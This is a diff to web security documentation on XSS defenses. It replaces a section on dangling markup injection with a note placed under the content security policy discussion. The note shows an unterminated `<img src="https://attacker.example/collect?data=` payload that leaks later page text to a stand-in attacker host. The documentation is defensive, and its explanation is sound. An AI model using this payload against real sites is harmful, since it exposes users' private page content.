@@ -138,28 +138,6 @@ A website that uses server-side rendering builds pages on the server, using a fr
 
 In both cases, the general approach to defense is the same, and we'll go into this in detail in the next section. However, the specific tools and APIs you'll use will be different.
 
-## Dangling markup injection
-
-Dangling markup injection can expose page content without executing JavaScript. Unlike an injection that adds a `script` element or an event handler, it can rely on the HTML parser treating subsequent content as part of an unterminated attribute.
-
-For example, suppose a page inserts untrusted text into HTML and later displays a private message:
-
-```html
-<p>Search: USER_INPUT</p>
-<p>Private message: example message</p>
-```
-
-If the input is `<img src="/collect?data=`, the resulting markup is:
-
-```html
-<p>Search: <img src="/collect?data=</p>
-<p>Private message: example message</p>
-```
-
-The opening quote in `src` has no matching closing quote in this fragment. If a later quote closes the attribute, the browser can treat the intervening text as part of the image URL. A request to an attacker-controlled destination could then disclose that text. Whether a request is made depends on the surrounding markup and browser behavior. Other URL-bearing attributes can also be relevant.
-
-Prevent this by using context-appropriate [output encoding](#output_encoding) for untrusted input and avoiding HTML parsing when inserting plain text. Quote attribute values and validate URLs before using them as resource destinations. A content security policy that restricts resource destinations can provide additional protection.
-
 ## Defenses against XSS
 
 If you need to include external input in your site's pages, there are two main defenses against XSS:
@@ -329,6 +307,11 @@ element.innerHTML = trustedHTML;
 Output encoding and sanitization are all about preventing malicious scripts from getting into a site's pages. One of the main functions of a content security policy is to prevent malicious scripts from being executed even if they are in a site's pages. That is, it is a backup in case the other defenses fail.
 
 The recommended approach to mitigating XSS with a CSP is a [strict CSP](/en-US/docs/Web/HTTP/Guides/CSP#strict_csp), which uses a [nonce](/en-US/docs/Web/HTTP/Guides/CSP#nonces) or a [hash](/en-US/docs/Web/HTTP/Guides/CSP#hashes) to indicate to the browser which scripts it expects to see in the document. If an attacker manages to insert malicious `<script>` elements, then they won't have the correct {{Glossary("Nonce", "nonce")}} or hash, and the browser will not execute them. Additionally, various common XSS vectors are disallowed completely: inline event handlers, `javascript:` URLs, and APIs like `eval()` that execute their arguments as JavaScript.
+
+> [!NOTE]
+> A CSP can block injected JavaScript while unsanitized input still lets an attacker inject HTML. In a dangling markup attack, the browser treats later page content as part of an unterminated attribute instead of executing a script. For example, if a page renders `<p>Search: USER_INPUT</p><p>Private message: example</p>`, the input `<img src="https://attacker.example/collect?data=` can cause the later text to become part of the image URL when a subsequent quote closes the attribute. The request may disclose that text to the attacker. The exact result depends on the surrounding markup and browser behavior.
+>
+> This differs from the script and event-handler examples above because the injected markup does not run JavaScript. Resource URL attributes such as `src` are relevant. A CSP can also restrict resource destinations, but output encoding or sanitization remains necessary.
 
 ## Defense summary checklist
 
